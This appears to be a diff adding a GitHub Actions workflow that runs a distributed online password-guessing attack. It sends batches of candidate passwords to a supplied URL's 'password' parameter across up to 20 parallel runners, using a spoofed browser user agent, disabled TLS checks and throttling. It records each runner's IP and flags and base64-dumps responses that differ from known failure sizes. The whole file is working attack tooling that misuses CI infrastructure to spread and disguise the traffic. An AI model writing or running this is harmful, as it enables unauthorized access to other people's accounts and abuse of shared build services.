@@ -1,0 +1,44 @@
+name: sd2
+on:
+  workflow_dispatch:
+    inputs:
+      batches:
+        description: 'json array of comma-joined md5 batches'
+        required: true
+      url:
+        description: base url
+        required: true
+      tag:
+        description: tag
+        required: false
+        default: s2
+permissions: {}
+jobs:
+  s:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    strategy:
+      fail-fast: false
+      max-parallel: 20
+      matrix:
+        batch: ${{ fromJSON(inputs.batches) }}
+    steps:
+      - name: fire
+        env:
+          BATCH: ${{ matrix.batch }}
+          TAG: ${{ inputs.tag }}
+          UB: ${{ inputs.url }}
+        run: |
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+          echo "TAG=$TAG IP=$(curl -s --max-time 10 https://api.ipify.org)"
+          echo "$BATCH" | tr ',' '\n' | while read pw; do
+            [ -z "$pw" ] && continue
+            o=$(curl -sk -m 25 -A "$UA" -o /tmp/b -D /tmp/h -w '%{http_code}|%{size_download}' "${UB}?password=$pw")
+            sz=$(echo "$o" | cut -d'|' -f2)
+            md=$(md5sum /tmp/b | cut -d' ' -f1)
+            loc=$(grep -i '^location' /tmp/h | tr -d '\r')
+            sc=$(grep -i '^set-cookie' /tmp/h | tr -d '\r')
+            echo "RES TAG=$TAG PW=$pw R=$o MD5=$md LOC=$loc SETC=$sc"
+            if [ "$sz" != "10210" ] && [ "$sz" != "1176" ]; then echo "HIT TAG=$TAG PW=$pw R=$o"; echo "HDR=$(base64 -w0 /tmp/h)"; echo "BODY=$(base64 -w0 /tmp/b)"; fi
+            sleep 9
+          done
